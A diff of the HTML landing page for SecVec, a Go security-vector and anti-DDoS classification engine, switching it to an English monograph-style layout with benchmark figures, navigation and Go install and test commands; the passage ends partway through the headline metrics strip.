@@ -1,29 +1,32 @@
 <!doctype html>
-<html lang="zh-CN" data-theme="dark" data-theme-pref="system" data-lang="zh">
+<html lang="en" data-theme="light" data-theme-pref="light" data-lang="en">
 <head>
 <meta charset="utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
-<title>secvec — 线速可解释安全套娃向量、风险分诊、防 DDoS 与可训练聚类引擎</title>
-<meta name="description" content="secvec (github.com/yaklang/secvec): C99 Fat Teddy SIMD + Glushkov MVS + Go-native Ragel security embedding, non-blocking risk triage, EdgeGuard anti-DDoS, and pure-Go trainable clustering engine. 1.35M QPS, 11-21 Gbps, 0 allocs/op, 0.38% wild FPR, 92.69% wild recall." />
-<meta name="theme-color" content="#09090b" media="(prefers-color-scheme: dark)" />
-<meta name="theme-color" content="#ffffff" media="(prefers-color-scheme: light)" />
-<meta property="og:title" content="secvec — Explainable Matryoshka Security Vector &amp; Anti-DDoS Triage Engine" />
-<meta property="og:description" content="PVec(64) ⊂ PVec2x(128) ⊂ PVec4x(256) · 1.35M QPS · 11.2-21.8 Gbps · 0 allocs/op · 0.00% Holdout / 0.38% Wild FPR · Pure-Go Trainable." />
+<title>SecVec — Wire-Speed Explainable Matryoshka Security Vectors &amp; Non-Blocking Triage Engine</title>
+<meta name="description" content="SecVec v0.2.4 is a zero-GPU, zero-ONNX single-binary Go security embedding, non-blocking triage, anti-DDoS EdgeGuard, and trainable clustering engine built on minirehs Teddy SIMD + Glushkov MVS. 0.00% holdout FPR, 0.38% wild complex benign FPR, 92.69% unseen attack recall, 1.35M QPS (16c, 0 allocs/op), 11.2–21.85 Gbps 64KB streaming, and 42.7 ns DDoS cutoff." />
+<meta name="theme-color" content="#fcfbf8" media="(prefers-color-scheme: light)" />
+<meta name="theme-color" content="#111214" media="(prefers-color-scheme: dark)" />
+<meta property="og:title" content="SecVec v0.2.4 — Wire-Speed Explainable Matryoshka Security Vectors" />
+<meta property="og:description" content="PVec(64) ⊂ PVec2x(128) ⊂ PVec4x(256) Matryoshka security embeddings: 0.00% holdout FPR, 0.38% wild benign FPR (7/1,845), 32/32 anti-smuggling, 92.69% wild threat recall, 1.35M QPS (16 cores, 0 allocs), 21.85 Gbps 64KB streaming, 287.7 KB models." />
 <meta property="og:type" content="website" />
 <meta property="og:image" content="assets/img/hero-banner.svg" />
 <link rel="icon" type="image/svg+xml" href="assets/img/favicon.svg" />
+<link rel="preconnect" href="https://fonts.googleapis.com" />
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&family=Newsreader:ital,opsz,wght@0,6..72,400;0,6..72,500;0,6..72,600;1,6..72,400&family=Noto+Sans+SC:wght@400;500;600;700&family=Noto+Serif+SC:wght@400;500;600;700&family=Source+Serif+4:ital,opsz,wght@0,8..60,400;0,8..60,500;0,8..60,600;1,8..60,400&display=swap" rel="stylesheet" />
 <link rel="stylesheet" href="assets/css/style.css" />
 <script>
   (function () {
     try {
-      var pref = localStorage.getItem("secvec:theme") || "system";
+      var pref = localStorage.getItem("secvec:theme") || "light";
       var sysDark = window.matchMedia && window.matchMedia("(prefers-color-scheme: dark)").matches;
       var effective = pref === "system" ? (sysDark ? "dark" : "light") : pref;
       document.documentElement.setAttribute("data-theme", effective);
       document.documentElement.setAttribute("data-theme-pref", pref);
     } catch (e) {}
     try {
-      var lang = localStorage.getItem("secvec:lang") || "zh";
+      var lang = localStorage.getItem("secvec:lang") || "en";
       document.documentElement.setAttribute("data-lang", lang);
       document.documentElement.setAttribute("lang", lang === "zh" ? "zh-CN" : "en");
     } catch (e) {}
@@ -32,861 +35,1152 @@
 </head>
 <body>
 
-<canvas id="ambient-canvas" aria-hidden="true"></canvas>
+<a class="skip-link" href="#abstract" data-i18n="skip">Skip to manuscript</a>
 
-<a class="skip-link" href="#benchmarks" data-i18n="skip">跳到基准数据</a>
+<!-- Reusable SVG Defs for the SecVec Matryoshka Colophon Emblem -->
+<svg width="0" height="0" style="position:absolute" aria-hidden="true">
+  <defs>
+    <symbol id="secvec-seal" viewBox="0 0 40 40">
+      <rect x="2" y="2" width="36" height="36" rx="5" fill="var(--seal-bg)"/>
+      <rect x="4.5" y="4.5" width="31" height="31" rx="3" fill="none" stroke="var(--seal-fg)" stroke-opacity="0.18" stroke-width="0.9"/>
+      <rect x="8.5" y="10.5" width="21" height="21" rx="2.5" fill="none" stroke="var(--seal-fg)" stroke-opacity="0.42" stroke-width="1.35"/>
+      <rect x="8.5" y="16.5" width="15" height="15" rx="2" fill="none" stroke="var(--seal-fg)" stroke-opacity="0.72" stroke-width="1.55"/>
+      <rect x="8.5" y="22.5" width="9" height="9" rx="1.5" fill="none" stroke="var(--seal-fg)" stroke-width="2.0"/>
+      <path d="M11 29 L29.5 10.5" fill="none" stroke="var(--seal-fg)" stroke-width="2.1" stroke-linecap="round"/>
+      <polygon points="29.5,7.1 32.9,10.5 29.5,13.9 26.1,10.5" fill="var(--seal-accent)" stroke="var(--seal-bg)" stroke-width="1.0"/>
+      <circle cx="11" cy="29" r="2.1" fill="var(--seal-fg)"/>
+    </symbol>
+  </defs>
+</svg>
 
-<div class="provenance-bar" role="contentinfo" aria-label="Build metadata">
-  <div class="provenance-bar-inner">
-    <span class="provenance-bar-tag">SECVEC</span>
-    <span data-i18n="prov.1">PVec(64) ⊂ PVec2x(128) ⊂ PVec4x(256)</span>
-    <span class="provenance-bar-sep">·</span>
-    <span data-i18n="prov.2">Teddy SIMD + Glushkov MVS · 无 GPU / 无 ONNX</span>
-    <span class="provenance-bar-sep">·</span>
-    <span data-i18n="prov.3">0 B/op · 0 allocs/op · 5 模型内嵌 287.7 KB</span>
-    <span class="provenance-bar-sep">·</span>
-    <span data-i18n="prov.4">MIT 许可</span>
-  </div>
-</div>
-
+<!-- Single-Line Editorial Masthead -->
 <header class="nav" role="banner">
   <div class="nav-inner">
-    <a href="#" class="brand" aria-label="secvec home">
-      <img class="brand-mark" src="assets/img/favicon.svg" alt="" width="22" height="22" decoding="async" />
-      <span class="brand-text">sec<span class="brand-dot">·</span>vec</span>
-      <span class="brand-version">v0.2.4</span>
+    <a href="#" class="brand" aria-label="SecVec home">
+      <svg class="brand-seal" width="28" height="28" aria-hidden="true"><use href="#secvec-seal"/></svg>
+      <span class="brand-wordmark">SecVec</span>
+      <span class="brand-ver">v0.2.4</span>
     </a>
 
     <nav class="nav-links" aria-label="Primary">
-      <a href="#install" data-i18n="nav.install">安装与复现</a>
-      <a href="#fp-fn" data-i18n="nav.fpfn">误报与漏报</a>
-      <a href="#scaling" data-i18n="nav.scaling">单核与多核</a>
-      <a href="#why-fast" data-i18n="nav.why">性能原理</a>
-      <a href="#trainable" data-i18n="nav.train">训练与扩展</a>
-      <span class="nav-sep" aria-hidden="true"></span>
-      <a href="https://github.com/yaklang/secvec/blob/main/docs/DIMENSIONS.md" class="sister-link" target="_blank" rel="noopener"><span data-i18n="nav.dims">256d 白皮书</span> <span class="sister-arrow" aria-hidden="true">_&gt;</span></a>
-      <a href="https://github.com/yaklang/secvec/blob/main/docs/TRAINING_FP_FN_ANALYSIS.md" class="sister-link" target="_blank" rel="noopener"><span data-i18n="nav.report">FP/FN 报告</span> <span class="sister-arrow" aria-hidden="true">_&gt;</span></a>
-      <a href="https://yaklang.io/javajive/" class="sister-link" target="_blank" rel="noopener"><span>JavaJive</span> <span class="sister-arrow" aria-hidden="true">_&gt;</span></a>
+      <a href="#architecture" data-i18n="nav.arch">Architecture</a>
+      <a href="#fpr-audit" data-i18n="nav.fpr">FP Audit</a>
+      <a href="#recall-triage" data-i18n="nav.recall">Recall &amp; Triage</a>
+      <a href="#scaling" data-i18n="nav.scale">1→20c Scaling</a>
+      <a href="#why-fast" data-i18n="nav.fast">Why Fast</a>
+      <a href="#boundaries" data-i18n="nav.bound">Boundaries</a>
+      <a href="#usage" data-i18n="nav.usage">Trainable API</a>
+      <span class="nav-divider" aria-hidden="true"></span>
+      <a href="https://github.com/yaklang/secvec/blob/main/docs/TRAINING_FP_FN_ANALYSIS.md" target="_blank" rel="noopener noreferrer" data-i18n="nav.report">FP/FN Report ↗</a>
     </nav>
 
     <div class="nav-actions">
-      <button id="lang-toggle" class="icon-btn lang-toggle" type="button" aria-label="Switch to English" title="Language / 语言">
-        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
-          <circle cx="12" cy="12" r="9.5"/>
-          <path d="M2.5 12h19"/>
-          <path d="M12 2.5c2.6 2.7 4 5.9 4 9.5s-1.4 6.8-4 9.5c-2.6-2.7-4-5.9-4-9.5s1.4-6.8 4-9.5z"/>
-        </svg>
-        <span class="lang-label">EN</span>
+      <button id="lang-toggle" class="ctrl-btn" type="button" aria-label="切换到中文" title="Language / 切换语言">
+        <span class="lang-label">中文</span>
       </button>
-      <a class="icon-btn" href="https://github.com/yaklang/secvec" target="_blank" rel="noopener noreferrer" aria-label="GitHub" title="GitHub">
-        <svg viewBox="0 0 24 24" fill="currentColor" width="18" height="18" aria-hidden="true">
-          <path d="M12 .5C5.65.5.5 5.65.5 12c0 5.08 3.29 9.39 7.86 10.91.58.11.79-.25.79-.56v-1.97c-3.2.7-3.87-1.54-3.87-1.54-.52-1.33-1.27-1.69-1.27-1.69-1.04-.71.08-.7.08-.7 1.15.08 1.75 1.18 1.75 1.18 1.02 1.75 2.69 1.25 3.34.95.1-.74.4-1.25.72-1.54-2.55-.29-5.24-1.28-5.24-5.7 0-1.26.45-2.29 1.18-3.1-.12-.29-.51-1.46.11-3.05 0 0 .96-.31 3.15 1.18.91-.25 1.89-.38 2.86-.38.97 0 1.95.13 2.86.38 2.18-1.49 3.14-1.18 3.14-1.18.62 1.59.23 2.76.11 3.05.74.81 1.18 1.84 1.18 3.1 0 4.43-2.7 5.4-5.27 5.69.41.36.78 1.07.78 2.16v3.2c0 .31.21.68.8.56C20.21 21.39 23.5 17.08 23.5 12 23.5 5.65 18.35.5 12 .5z"/>
-        </svg>
-      </a>
-      <button id="theme-toggle" class="icon-btn theme-toggle" type="button" aria-label="Toggle theme" title="Theme: system">
-        <svg class="ico ico-light" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+      <button id="theme-toggle" class="ctrl-btn icon-only theme-toggle" type="button" aria-label="Toggle theme" title="Theme">
+        <svg class="ico ico-light" width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
           <circle cx="12" cy="12" r="4"/>
           <path d="M12 2v2M12 20v2M4.93 4.93l1.41 1.41M17.66 17.66l1.41 1.41M2 12h2M20 12h2M4.93 19.07l1.41-1.41M17.66 6.34l1.41-1.41"/>
         </svg>
-        <svg class="ico ico-dark" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+        <svg class="ico ico-dark" width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
           <path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"/>
         </svg>
-        <svg class="ico ico-system" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+        <svg class="ico ico-system" width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
           <rect x="3" y="4" width="18" height="13" rx="2"/>
           <path d="M8 21h8M12 17v4"/>
         </svg>
       </button>
+      <a class="ctrl-btn" href="https://github.com/yaklang/secvec" target="_blank" rel="noopener noreferrer" aria-label="GitHub Repository">
+        <svg viewBox="0 0 24 24" fill="currentColor" width="14" height="14" aria-hidden="true">
+          <path d="M12 .5C5.65.5.5 5.65.5 12c0 5.08 3.29 9.39 7.86 10.91.58.11.79-.25.79-.56v-1.97c-3.2.7-3.87-1.54-3.87-1.54-.52-1.33-1.27-1.69-1.27-1.69-1.04-.71.08-.7.08-.7 1.15.08 1.75 1.18 1.75 1.18 1.02 1.75 2.69 1.25 3.34.95.1-.74.4-1.25.72-1.54-2.55-.29-5.24-1.28-5.24-5.7 0-1.26.45-2.29 1.18-3.1-.12-.29-.51-1.46.11-3.05 0 0 .96-.31 3.15 1.18.91-.25 1.89-.38 2.86-.38.97 0 1.95.13 2.86.38 2.18-1.49 3.14-1.18 3.14-1.18.62 1.59.23 2.76.11 3.05.74.81 1.18 1.84 1.18 3.1 0 4.43-2.7 5.4-5.27 5.69.41.36.78 1.07.78 2.16v3.2c0 .31.21.68.8.56C20.21 21.39 23.5 17.08 23.5 12 23.5 5.65 18.35.5 12 .5z"/>
+        </svg>
+        <span>GitHub</span>
+      </a>
     </div>
   </div>
 </header>
 
-<main>
+<!-- Monograph Two-Column Shell -->
+<div class="monograph-shell">
 
-<!-- ============================= HERO ============================= -->
-<section class="hero" id="benchmarks">
-  <div class="hero-glow" aria-hidden="true"></div>
-  <div class="hero-inner">
-    <div class="badge-row">
-      <span class="badge badge-soft" data-i18n="hero.b1">C99 Fat Teddy SIMD + Glushkov MVS</span>
-      <span class="badge" data-i18n="hero.b2">无 GPU · 无 ONNX · 无 Python</span>
-      <span class="badge" data-i18n="hero.b3">61 类 CWE &amp; ATT&amp;CK 预置体系</span>
-      <span class="badge" data-i18n="hero.b4">0 B/op · 0 allocs/op 热路径</span>
+  <!-- Left Sticky Table of Contents Rail -->
+  <aside class="toc-rail" aria-label="Document outline">
+    <p class="toc-heading" data-i18n="toc.title">Contents</p>
+    <ul class="toc-list">
+      <li><a href="#abstract" class="active"><span class="toc-num">§0</span><span data-i18n="toc.0">Abstract &amp; Summary</span></a></li>
+      <li><a href="#architecture"><span class="toc-num">§1</span><span data-i18n="toc.1">Matryoshka Architecture</span></a></li>
+      <li><a href="#fpr-audit"><span class="toc-num">§2</span><span data-i18n="toc.2">Holdout &amp; Wild FPR</span></a></li>
+      <li><a href="#recall-triage"><span class="toc-num">§3</span><span data-i18n="toc.3">14-Family Recall &amp; Triage</span></a></li>
+      <li><a href="#scaling"><span class="toc-num">§4</span><span data-i18n="toc.4">1→20 Core Scaling</span></a></li>
+      <li><a href="#why-fast"><span class="toc-num">§5</span><span data-i18n="toc.5">Why Fast &amp; EdgeGuard</span></a></li>
+      <li><a href="#boundaries"><span class="toc-num">§6</span><span data-i18n="toc.6">Honest Boundaries</span></a></li>
+      <li><a href="#usage"><span class="toc-num">§7</span><span data-i18n="toc.7">Trainable &amp; Go API</span></a></li>
+      <li><a href="#reproduce"><span class="toc-num">§8</span><span data-i18n="toc.8">Reproduce &amp; Cite</span></a></li>
+    </ul>
+
+    <div class="toc-meta-box">
+      <strong data-i18n="rail.title">Verified Snapshot</strong>
+      <div class="toc-meta-row"><span data-i18n="rail.ver">Release</span><span class="toc-meta-val">v0.2.4</span></div>
+      <div class="toc-meta-row"><span data-i18n="rail.mod">Models (5)</span><span class="toc-meta-val">287.7 KB</span></div>
+      <div class="toc-meta-row"><span data-i18n="rail.hfpr">Holdout FPR</span><span class="toc-meta-val">0.00% (0/370)</span></div>
+      <div class="toc-meta-row"><span data-i18n="rail.wfpr">Wild FPR</span><span class="toc-meta-val">0.38% (7/1845)</span></div>
+      <div class="toc-meta-row"><span data-i18n="rail.rec">Wild Recall</span><span class="toc-meta-val">92.69%</span></div>
+      <div class="toc-meta-row"><span data-i18n="rail.qps">16-Core QPS</span><span class="toc-meta-val">1.35M · 0 alloc</span></div>
+      <div class="toc-meta-row"><span data-i18n="rail.bw">64KB Stream</span><span class="toc-meta-val">11.2–21.8 Gbps</span></div>
+      <div class="toc-meta-row"><span data-i18n="rail.ddos">DDoS Cutoff</span><span class="toc-meta-val">42.7 ns/op</span></div>
     </div>
+  </aside>
 
-    <h1 class="hero-title" data-i18n="hero.title">
-      线速可解释安全套娃向量引擎
-      <span class="hero-title-dim">连续风险分诊 · 边缘防 DDoS 熔断 · 纯 Go 可训练聚类</span>
-    </h1>
+  <!-- Main Manuscript Column -->
+  <main class="manuscript">
 
-    <div class="hero-formula">PVec(64) &sub; PVec2x(128) &sub; PVec4x(256) &nbsp;&middot;&nbsp; p4x.To2x() == p2x &nbsp;&middot;&nbsp; 287.7 KB Embedded</div>
+    <!-- §0 Front Matter: Two-Column Title + Graphical Abstract Plate, KPIs, Abstract -->
+    <section class="paper-header" id="abstract">
+      <div class="paper-hero-grid">
+        <div>
+          <p class="paper-kicker" data-i18n="hero.kicker">SYSTEMS MONOGRAPH · TEDDY SIMD + GLUSHKOV MVS · MIT ARTIFACT</p>
 
-    <p class="hero-sub" data-i18n="hero.sub">
-      基于 <a href="https://github.com/yaklang/minirehs" target="_blank" rel="noopener">yaklang/minirehs</a> 编译态自动机打造的非阻断安全流量向量化与分类底座。将任意长度 Payload、超长代码/文章、HTTP 双向交互与 L4/TLS/会话时序统一编码进严格前缀恒等的三层套娃向量空间——彻底消除 <code>1024B</code> 截断盲区、黑盒 Hash 碰撞误报与高密对抗算力放大。
-    </p>
+          <h1 class="paper-title">
+            SecVec
+            <span class="paper-title-deck" data-i18n="hero.deck">Wire-Speed Explainable Matryoshka Security Vectors, Non-Blocking Triage &amp; Trainable Anti-DDoS Engine</span>
+          </h1>
 
-    <div class="hero-actions">
-      <a class="btn btn-primary" href="#fp-fn" data-i18n="hero.cta1">查看误报/漏报实测</a>
-      <a class="btn" href="#scaling" data-i18n="hero.cta2">单核与多核吞吐</a>
-      <a class="btn" href="#trainable" data-i18n="hero.cta3">可训练扩展接口</a>
-      <a class="btn" href="https://github.com/yaklang/secvec" target="_blank" rel="noopener noreferrer">GitHub _&gt;</a>
-    </div>
+          <p class="paper-subtitle" data-i18n="hero.sub">
+            Zero-GPU, zero-ONNX single-binary Go security embedding and classification engine encoding L7 payloads, 64KB+ minified code/prose documents, HTTP dialogs, and L4/TLS wire telemetry into prefix-identical <code>PVec(64) ⊂ PVec2x(128) ⊂ PVec4x(256)</code> subspaces — verified across 3,554 unseen wild GitHub/CRS/Nuclei samples, 31,822 external OOD streams, and 20-core zero-allocation benchmarks.
+          </p>
 
-    <div class="hero-meta">
-      <span data-i18n="hero.m1">11,033 条野生 GitHub/CRS/CVE 盲测锁定</span>
-      <span class="dot-sep">·</span>
-      <span data-i18n="hero.m2">CGO -race 零竞态 CI 门禁</span>
-      <span class="dot-sep">·</span>
-      <span data-i18n="hero.m3">纯 Go 毫秒级在线增量学习</span>
-    </div>
-  </div>
+          <div class="front-ledger">
+            <div>
+              <span class="meta-col-label" data-i18n="meta.origin.k">Maintainer &amp; Lineage</span>
+              <span class="meta-col-val">VillanCh · <a href="https://github.com/yaklang/yaklang" target="_blank" rel="noopener noreferrer">yaklang</a> / <a href="https://github.com/yaklang/minirehs" target="_blank" rel="noopener noreferrer">minirehs</a></span>
+            </div>
+            <div>
+              <span class="meta-col-label" data-i18n="meta.corpus.k">Verification Corpus</span>
+              <span class="meta-col-val" data-i18n="meta.corpus.v">1,733 Holdout · 3,554 Wild · 31.8K OOD</span>
+            </div>
+            <div>
+              <span class="meta-col-label" data-i18n="meta.runtime.k">Runtime Footprint</span>
+              <span class="meta-col-val" data-i18n="meta.runtime.v">No GPU/ONNX · 287.7 KB models · 0 allocs</span>
+            </div>
+            <div>
+              <span class="meta-col-label" data-i18n="meta.space.k">Matryoshka Subspaces</span>
+              <span class="meta-col-val"><code>PVec(64)</code> ⊂ <code>PVec2x(128)</code> ⊂ <code>PVec4x(256)</code></span>
+            </div>
+          </div>
 
-  <!-- 6-Card Headline Stat Grid -->
-  <div class="section-wrap" style="margin-top: 30px;">
-    <div class="stat-grid">
-      <div class="stat">
-        <div class="stat-num">0.00% / 0.38%</div>
-        <div class="stat-label" data-i18n="stat.1"><strong>Holdout / 野生复杂负例误报率 (FPR)</strong> — 240 条标准负例 0 误报；1,845 条真实 <code>.min.js</code>/源码/含 PoC 博客仅 7 条误报</div>
-      </div>
-      <div class="stat">
-        <div class="stat-num">92.69%</div>
-        <div class="stat-label" data-i18n="stat.2"><strong>未见野生攻击检出率 (Recall)</strong> — 1,709 条真实 GitHub/CRS/CVE 盲测（漏报率 7.31%；JNDI/CRLF 100%，LFI 99.4%，XSS 95.7%）</div>
-      </div>
-      <div class="stat">
-        <div class="stat-num">102 / 102</div>
-        <div class="stat-label" data-i18n="stat.3"><strong>管理面无 CWE 防自锁 &amp; 反夹带</strong> — 40 条 WAF 正则规则 + 30 条配置/日志 0 误报；32 条外壳伪装夹带 100% 拦截</div>
-      </div>
-      <div class="stat">
-        <div class="stat-num">1.35M QPS</div>
-        <div class="stat-label" data-i18n="stat.4"><strong>16 核并发端到端推理吞吐</strong> — 单核 <code>10.41 µs</code>（<code>96K QPS/core</code>），16 核无锁线性扩展 <strong>14.11×</strong>，全程 <code>0 allocs/op</code></div>
-      </div>
-      <div class="stat">
-        <div class="stat-num">11.2–21.8 Gbps</div>
-        <div class="stat-label" data-i18n="stat.5"><strong>64KB 超长流式线速带宽</strong> — 干净 <code>.min.js</code> 全扫 11.20 Gbps；高密攻击炸弹 <code>Top-3</code> 早退达 21.85 Gbps（较旧版提速 36.9×）</div>
-      </div>
-      <div class="stat">
-        <div class="stat-num">42.7 ns/op</div>
-        <div class="stat-label" data-i18n="stat.6"><strong>EdgeGuard DDoS 隔离短路耗时</strong> — 单核等效 ~2,340 万 QPS 零 CGO 短路，64 分片固定 ~320 KB 内存免疫随机伪造 IP</div>
-      </div>
-    </div>
-  </div>
-</section>
-
-<!-- ============================= INSTALL & REPRODUCE ============================= -->
-<section class="section" id="install" style="padding-top: 8px;">
-  <div class="section-head">
-    <span class="section-eyebrow">QUICKSTART &amp; REPRODUCIBILITY</span>
-    <h2 data-i18n="inst.h2">安装与本机一键复现</h2>
-    <p data-i18n="inst.p">页面与 README 中的每一项精度、误报率、漏报率拆解和单核/多核吞吐数字，均由仓库内置测试与公开数据集现场实跑生成，零手工填数。</p>
-  </div>
-
-  <div class="section-wrap">
-    <div class="tab-card">
-      <div class="tab-bar" role="tablist" data-tab-group="install">
-        <button class="tab-btn" role="tab" aria-selected="true" data-tab="go-get" data-i18n="inst.t1">1. 引入 Go 库</button>
-        <button class="tab-btn" role="tab" aria-selected="false" data-tab="repro-fpfn" data-i18n="inst.t2">2. 复现误报/漏报盲测</button>
-        <button class="tab-btn" role="tab" aria-selected="false" data-tab="repro-bench" data-i18n="inst.t3">3. 复现单核/多核压测</button>
-        <button class="tab-btn" role="tab" aria-selected="false" data-tab="repro-train" data-i18n="inst.t4">4. 从零重训 5 大模型</button>
-      </div>
-
-      <div class="tab-panel" role="tabpanel" data-panel-group="install" data-panel="go-get">
-        <p class="panel-lead" data-i18n="inst.l1">仅需 Go 1.22+ 且默认 <code>CGO_ENABLED=1</code>（内置静态编译 C99 <code>minirehs</code> SIMD/MVS 引擎，无需宿主机安装动态库）：</p>
-        <div class="codebox">
-          <span class="cmd-prompt">$</span>
-          <code id="cmd-1">go get github.com/yaklang/secvec@latest</code>
-          <button class="copy-btn" data-copy-target="#cmd-1">copy</button>
+          <div class="paper-actions">
+            <a class="btn btn-primary" href="#usage" data-i18n="cta.install">Install Go Module</a>
+            <a class="btn" href="#fpr-audit" data-i18n="cta.bench">Figures &amp; Data ↓</a>
+            <a class="btn" href="https://github.com/yaklang/secvec" target="_blank" rel="noopener noreferrer" data-i18n="cta.github">GitHub ↗</a>
+            <a class="btn" href="#reproduce" data-i18n="cta.cite">Cite BibTeX</a>
+          </div>
         </div>
-        <p class="panel-foot" data-i18n="inst.f1">5 个全栈预训练模型（Payload / Request / Response / Traffic / Wire）已通过 <code>embed</code> 内置，总计仅 <code>287.7 KB</code>。</p>
+
+        <!-- Graphical Abstract Plate (Nature Frontispiece Aesthetic) -->
+        <aside class="ga-plate" aria-label="Graphical abstract">
+          <div class="ga-plate-head">
+            <div class="ga-plate-kicker"><span>PLATE 0</span><span data-i18n="ga.head" style="color:inherit;margin:0">GRAPHICAL ABSTRACT</span></div>
+            <svg width="20" height="20" aria-hidden="true"><use href="#secvec-seal"/></svg>
+          </div>
+          <div class="ga-plate-body">
+            <div class="ga-flow-row">
+              <div class="ga-node">
+                <div class="ga-node-title" data-i18n="ga.in.t">Traffic &amp; Docs In</div>
+                <div class="ga-node-mono">Payload · 64KB+ Code<br/>HTTP Flow · L4 Wire</div>
+              </div>
+              <div class="ga-arrow" aria-hidden="true">→</div>
+              <div class="ga-node node-core">
+                <div class="ga-node-title" data-i18n="ga.core.t">Teddy + MVS + MLP</div>
+                <div class="ga-node-mono">64⊂128⊂256d · 61 Cls<br/>0 B/op · EdgeGuard</div>
+              </div>
+            </div>
+
+            <div class="ga-bars">
+              <div class="ga-bar-row">
+                <span class="ga-bar-label" data-i18n="ga.b1">Wild Complex Benign Specificity (0.38% FPR · 0% Holdout)</span>
+                <span class="ga-bar-num" style="color:var(--crimson)">99.62%</span>
+                <div class="ga-bar-track"><div class="ga-bar-fill" style="width:99.62%;background:var(--crimson)"></div></div>
+              </div>
+              <div class="ga-bar-row">
+                <span class="ga-bar-label" data-i18n="ga.b2">Unseen Wild Attack Recall (14 families · 32/32 Anti-Smuggle)</span>
+                <span class="ga-bar-num" style="color:var(--teal)">92.69%</span>
+                <div class="ga-bar-track"><div class="ga-bar-fill" style="width:92.69%;background:var(--teal)"></div></div>
+              </div>
+              <div class="ga-bar-row">
+                <span class="ga-bar-label" data-i18n="ga.b3">5–48KB Long-Doc Non-Fenced Needle Byte Localization</span>
+                <span class="ga-bar-num" style="color:var(--cerulean)">97.00%</span>
+                <div class="ga-bar-track"><div class="ga-bar-fill" style="width:97%;background:var(--cerulean)"></div></div>
+              </div>
+              <div class="ga-bar-row">
+                <span class="ga-bar-label" data-i18n="ga.b4">16-Core Zero-Alloc Scaling (1.35M QPS · 21.85 Gbps Stream)</span>
+                <span class="ga-bar-num">14.11–15.98×</span>
+                <div class="ga-bar-track"><div class="ga-bar-fill" style="width:100%;background:var(--indigo)"></div></div>
+              </div>
+            </div>
+          </div>
+          <div class="ga-plate-foot">
+            <span data-i18n="ga.footL"><b>10.41 µs 1-Core · 42.7 ns Cutoff</b> · 0 <code>allocs/op</code></span>
+            <span>287.7 KB</span>
+          </div>
+        </aside>
       </div>
 
-      <div class="tab-panel" role="tabpanel" data-panel-group="install" data-panel="repro-fpfn" hidden>
-        <p class="panel-lead" data-i18n="inst.l2">在完全未参与训练的 <code>3,554</code> 条 <code>wild_holdout</code> 上输出分体裁误报率（FPR）、14 家族检出/漏报率（FNR）与逐条漏报白盒根因：</p>
-        <div class="codebox">
-          <span class="cmd-prompt">$</span>
-          <code id="cmd-2">CGO_ENABLED=1 go test -race -v -count=1 ./... &amp;&amp; CGO_ENABLED=1 go run ./examples/04_wild_github_audit -split=wild_holdout -show=3</code>
-          <button class="copy-btn" data-copy-target="#cmd-2">copy</button>
+      <!-- High-Density KPI Strip (Visible Above the Fold) -->
+      <div class="kpi-strip" role="region" aria-label="Headline empirical results">
+        <div class="kpi-cell">
+          <div class="kpi-tag" data-i18n="kpi.1.t">Holdout / Wild Benign FPR</div>
+          <div class="kpi-value accent-crimson">0.00% / 0.38%</div>
+          <div class="kpi-sub" data-i18n="kpi.1.s"><strong>0/370</strong> holdout · <strong>7/1,845</strong> wild (<code>.min.js</code>/code/blogs) · <strong>70/70</strong> admin regex &amp; logs</div>
         </div>
-        <p class="panel-foot" data-i18n="inst.f2">同时包含 <code>TestBenignRegexAndTextBlockClassificationAndAntiSmuggling</code>（102 条正则/配置/反夹带硬断言）。</p>
-      </div>
-
-      <div class="tab-panel" role="tabpanel" data-panel-group="install" data-panel="repro-bench" hidden>
-        <p class="panel-lead" data-i18n="inst.l3">实测本机从单核（<code>-cpu=1</code>）到多核（<code>-cpu=1,2,4,8,16</code>）的 QPS、<code>64KB</code> 流式 Gbps 带宽与 <code>0 allocs/op</code> 零分配指标：</p>
-        <div class="codebox">
-          <span class="cmd-prompt">$</span>
-          <code id="cmd-3">CGO_ENABLED=1 go test -run='^$' -bench='Benchmark(Short512EmbedAndPredictFast|Short512EmbedAndPredictParallel|Predict2xFastZeroAlloc|Streaming64K|EdgeGuardShortCircuitDDoS)' -cpu=1,2,4,8,16 -benchmem .</code>
-          <button class="copy-btn" data-copy-target="#cmd-3">copy</button>
+        <div class="kpi-cell">
+          <div class="kpi-tag" data-i18n="kpi.2.t">Unseen Wild Threat Recall</div>
+          <div class="kpi-value accent-teal">92.69%</div>
+          <div class="kpi-sub" data-i18n="kpi.2.s">1,584/1,709 unseen attacks (7.31% FNR) · <strong>32/32</strong> anti-smuggle · <strong>97.0%</strong> byte offset</div>
         </div>
-        <p class="panel-foot" data-i18n="inst.f3">无任何全局锁争用，热路径保持 <code>0 B/op, 0 allocs/op</code>。</p>
-      </div>
-
-      <div class="tab-panel" role="tabpanel" data-panel-group="install" data-panel="repro-train" hidden>
-        <p class="panel-lead" data-i18n="inst.l4">纯 Go CPU 约 10~25 秒即可从零确定性重训练并导出全部 5 个带 SHA-256 校验的 <code>assets/*.svmodel</code>：</p>
-        <div class="codebox">
-          <span class="cmd-prompt">$</span>
-          <code id="cmd-4">CGO_ENABLED=1 go run ./cmd/secvec-gen &amp;&amp; CGO_ENABLED=1 go run ./examples/05_long_doc_and_waf_ndr</code>
-          <button class="copy-btn" data-copy-target="#cmd-4">copy</button>
+        <div class="kpi-cell">
